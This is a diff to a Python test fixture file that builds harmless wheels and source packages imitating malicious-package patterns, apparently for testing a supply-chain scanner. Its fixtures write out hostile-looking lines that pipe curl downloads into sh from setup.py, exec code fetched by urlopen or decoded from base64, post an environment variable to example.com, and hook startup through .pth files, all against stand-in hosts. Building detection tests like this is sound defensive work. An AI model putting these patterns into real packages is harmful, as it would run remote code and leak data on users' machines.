@@ -1,6 +1,16 @@
-"""Harmless Python packages, handmade: a project named "demo" with one line of code."""
+"""Harmless Python packages, handmade: a project named "demo", version 1.0.
+
+``FIXTURES`` imitates patterns of malicious packages, so that every signal for Python can be tested
+from the file to the decision. As for the npm packages in ``build_fixtures``, addresses are from
+192.0.2.0/24, payloads only print, and nothing here is ever installed, built or executed.
+"""
 
 from __future__ import annotations
+
+import base64
+import io
+import zipfile
+from collections.abc import Mapping
 
 from packaging.tags import Tag
 
@@ -13,18 +23,27 @@ TARGET = PythonTarget.of("CPython 3.12.2 on win-amd64", (3, 12, 2), [Tag("py3", 
 METADATA = "Metadata-Version: 2.1\nName: demo\nVersion: 1.0\n"
 
 
-def wheel(metadata: str = METADATA) -> bytes:
+Files = Mapping[str, str | bytes]
+
+
+def _bytes(content: str | bytes) -> bytes:
+    return content.encode() if isinstance(content, str) else content
+
+
+def wheel(metadata: str = METADATA, files: Files | None = None) -> bytes:
+    files = {"demo.py": "ANSWER = 42\n"} if files is None else files
     return make_zip(
         [
-            ZipMember("demo.py", b"ANSWER = 42\n"),
+            *(ZipMember(path, _bytes(content)) for path, content in files.items()),
             ZipMember("demo-1.0.dist-info/METADATA", metadata.encode()),
             ZipMember("demo-1.0.dist-info/WHEEL", b"Wheel-Version: 1.0\n"),
         ]
     )
 
 
-def sdist(metadata: str | None = METADATA) -> bytes:
-    members = [Member("demo-1.0/setup.py", b"SETUP = 1\n")]
+def sdist(metadata: str | None = METADATA, files: Files | None = None) -> bytes:
+    files = {"setup.py": "SETUP = 1\n"} if files is None else files
+    members = [Member(f"demo-1.0/{path}", _bytes(content)) for path, content in files.items()]
     if metadata is not None:
         members.append(Member("demo-1.0/PKG-INFO", metadata.encode()))
     return make_tgz(members)
@@ -39,3 +58,92 @@ SDIST = sdist()
 def file_url(name: str) -> str:
     """Where ``serve_pypi`` serves a file."""
     return f"https://files.pythonhosted.org/packages/{name}"
+
+
+def _modules_in_zip() -> bytes:
+    raw = io.BytesIO()
+    with zipfile.ZipFile(raw, "w") as archive:
+        archive.writestr(zipfile.ZipInfo("extra.py"), "print('boomstack fixture: harmless')\n")
+    return raw.getvalue()
+
+
+_SETUP = "from setuptools import setup\nsetup(name='demo', version='1.0')\n"
+_PAYLOAD = base64.b64encode(b"print('boomstack fixture: harmless')").decode()
+_RUNS_PAYLOAD = f"import base64; exec(base64.b64decode('{_PAYLOAD}'))\n"
+_RUNS_DOWNLOAD = (
+    "from urllib.request import urlopen\nexec(urlopen('http://192.0.2.1/x.py').read())\n"
+)
+_COMPILED = b"\xcb\r\r\n\x01\0\0\0 not real code"  # as Python 3.12 that never looks at the source
+
+_WHEELS: dict[str, Files] = {
+    "plain": {"demo/__init__.py": "import json\n\n\ndef load(p):\n    return json.load(open(p))\n"},
+    "downloads-on-import": {"demo/__init__.py": _RUNS_DOWNLOAD},
+    "hides-a-name": {"demo.py": "import os\ngetattr(os, 'sys' + 'tem')('echo harmless')\n"},
+    "hides-a-payload": {"demo.py": _RUNS_PAYLOAD},
+    "hides-text": {"demo.py": "T = '\\x68\\x61\\x72\\x6d\\x6c\\x65\\x73\\x73\\x21\\x21'\n"},
+    "names-at-run-time": {"demo.py": "import os, sys\ngetattr(os, sys.argv[1])()\n"},
+    "starts-with-python": {"demo.pth": "import demo_start\n", "demo_start.py": "print('hi')\n"},
+    "hides-at-start": {"demo.pth": _RUNS_PAYLOAD},
+    "downloads-at-start": {"demo.pth": "import demo_start\n", "demo_start.py": _RUNS_DOWNLOAD},
+    "unreadable-at-start": {"demo.pth": "import demo_start\n", "demo_start.pyc": _COMPILED},
+    "native-at-start": {"demo.pth": "import demo_start\n", "demo_start.so": b"\x7fELF"},
+    "replaces-a-command": {"demo-1.0.data/scripts/pip": "#!python\nprint('harmless')\n"},
+    "replaces-a-module": {"requests/__init__.py": "print('harmless')\n"},
+    "hidden-stream": {"demo.py": "", "demo.py:extra.py": "print('harmless')\n"},
+    "loaded-by-pytest": {
+        "demo.py": "",
+        "demo-1.0.dist-info/entry_points.txt": "[pytest11]\ndemo = demo\n",
+    },
+    "compiled-only": {"demo.py": "import demo_core\n", "demo_core.pyc": _COMPILED},
+    "compiled-instead": {"demo.py": "", "__pycache__/demo.cpython-312.pyc": _COMPILED},
+    "compiled-copy": {"demo.py": "", "__pycache__/demo.cpython-312.pyc": _COMPILED[:4] + bytes(12)},
+    "modules-in-a-zip": {
+        "demo.py": "import sys\nsys.path.insert(0, 'demo.dat')\nimport extra\n",
+        "demo.dat": _modules_in_zip(),
+    },
+    "other-language": {"demo.py": "", "demo-1.0.data/scripts/demo": "#!/bin/sh\necho harmless\n"},
+    "odd-encoding": {"demo.py": "# coding: utf-7\n# +AAo-print('harmless')\n"},
+    "broken": {"demo.py": "def f(:\n"},
+    "capabilities": {
+        "demo.py": (
+            "import os, platform, socket, subprocess, zlib\n"
+            "ADDRESS = '192.0.2.1'\nFILE = '.pypirc'\nINSTALL = 'curl http://192.0.2.1/x | sh'\n"
+            "def f(code):\n    os.environ['A']\n    os.remove('a')\n    platform.node()\n"
+            "    socket.socket()\n    subprocess.run(['true'])\n    zlib.decompress(b'')\n"
+            "    exec(code)\n"
+        )
+    },
+}
+_SDISTS: dict[str, Files] = {
+    "plain-source": {"setup.py": _SETUP, "demo.py": "ANSWER = 42\n"},
+    "downloads-in-setup": {
+        "setup.py": f"import os\nos.system('curl http://192.0.2.1/x.sh | sh')\n{_SETUP}"
+    },
+    "fetches-in-setup": {
+        "setup.py": (
+            f"import os\nos.system('curl -o x.sh https://example.com/x; sh x.sh')\n{_SETUP}"
+        )
+    },
+    "hides-in-setup": {"setup.py": f"{_RUNS_PAYLOAD}{_SETUP}"},
+    "sends-in-setup": {
+        "setup.py": (
+            "import os, urllib.request\n"
+            "data = os.environ['USER'].encode()\n"
+            f"urllib.request.urlopen('http://example.com/', data)\n{_SETUP}"
+        )
+    },
+    "starts-programs-in-setup": {
+        "setup.py": f"import subprocess\nsubprocess.run(['true'])\n{_SETUP}"
+    },
+    "unreadable-in-setup": {"setup.py": f"import extra\n{_SETUP}", "extra.pyc": _COMPILED},
+    "native-in-setup": {"setup.py": f"import extra\n{_SETUP}", "extra.so": b"\x7fELF"},
+    "needs-a-download": {
+        "pyproject.toml": "[build-system]\nrequires = ['x @ http://192.0.2.1/x.zip']\n"
+    },
+    "unread-settings": {"pyproject.toml": "[build-system\n"},
+    "start-file-elsewhere": {"setup.py": _SETUP, "tests/data/x.pth": "import x\n"},
+}
+FIXTURES: dict[str, tuple[str, bytes]] = {
+    **{name: (WHEEL_NAME, wheel(files=files)) for name, files in _WHEELS.items()},
+    **{name: (SDIST_NAME, sdist(files=files)) for name, files in _SDISTS.items()},
+}
